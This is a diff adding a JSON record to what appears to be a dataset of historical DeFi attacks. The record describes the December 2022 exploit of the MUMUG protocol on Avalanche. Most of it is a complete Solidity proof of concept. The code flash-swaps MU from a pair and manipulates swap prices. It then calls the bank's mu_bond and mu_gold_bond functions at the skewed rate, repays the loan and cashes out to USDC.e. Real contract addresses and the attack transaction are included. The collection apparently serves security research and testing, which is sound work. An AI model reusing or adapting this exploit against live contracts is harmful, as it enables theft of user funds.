@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20221201_mumug",
+  "slug": "mumug_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "MUMUG",
+  "attack_date": "2022-12-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "MUMUG - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1601422462012469248\n// @TX\n// https://snowtrace.io/tx/0xab39a17cdc200c812ecbb05aead6e6f574712170eafbd73736b053b168555680\n\ninterface MUBank {\n    function mu_bond(address stable, uint256 amount) external;\n    function mu_gold_bond(address stable, uint256 amount) external;\n}\n\ncontract ContractTest is Test {\n    MUBank Bank = MUBank(0x4aA679402c6afcE1E0F7Eb99cA4f09a30ce228ab);\n    IERC20 MU = IERC20(0xD036414fa2BCBb802691491E323BFf1348C5F4Ba);\n    IERC20 MUG = IERC20(0xF7ed17f0Fb2B7C9D3DDBc9F0679b2e1098993e81);\n    IERC20 USDC_e = IERC20(0xA7D7079b0FEaD91F3e65f86E8915Cb59c1a4C664);\n    Uni_Router_V2 Router = Uni_Router_V2(0x60aE616a2155Ee3d9A68541Ba4544862310933d4);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x67d9aAb77BEDA392b1Ed0276e70598bf2A22945d); // MU MUG\n    uint256 FlashLoanAmount;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"avalanche\", 23_435_294);\n    }\n\n    function testExploit() public {\n        MU.approve(address(Router), type(uint256).max);\n        MUG.approve(address(Router), type(uint256).max);\n        USDC_e.approve(address(Router), type(uint256).max);\n        USDC_e.approve(address(Bank), type(uint256).max);\n        FlashLoanAmount = MU.balanceOf(address(Pair)) - 1;\n        Pair.swap(FlashLoanAmount, 0, address(this), new bytes(1));\n        MUGToUSDC_e();\n\n        emit log_named_decimal_uint(\"[End] Attacker USDC.e balance after exploit\", USDC_e.balanceOf(address(this)), 6);\n    }\n\n    function joeCall(address _sender, uint256 _amount0, uint256 _amount1, bytes calldata _data) external {\n        MUToUSDC_e();\n        Bank.mu_bond(address(USDC_e), 3300 * 1e18);\n        Bank.mu_gold_bond(address(USDC_e), 6990 * 1e18);\n        USDC_eToMU();\n        MU.transfer(address(Pair), FlashLoanAmount * 1000 / 997 + 1000);\n    }\n\n    function MUToUSDC_e() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(MU);\n        path[1] = address(USDC_e);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            MU.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function USDC_eToMU() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(USDC_e);\n        path[1] = address(MU);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            USDC_e.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function MUGToUSDC_e() internal {\n        address[] memory path = new address[](3);\n        path[0] = address(MUG);\n        path[1] = address(MU);\n        path[2] = address(USDC_e);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            MUG.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-12/MUMUG_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/BeosinAlert/status/1601422462012469248",
+      "https://snowtrace.io/tx/0xab39a17cdc200c812ecbb05aead6e6f574712170eafbd73736b053b168555680"
+    ]
+  }
+}
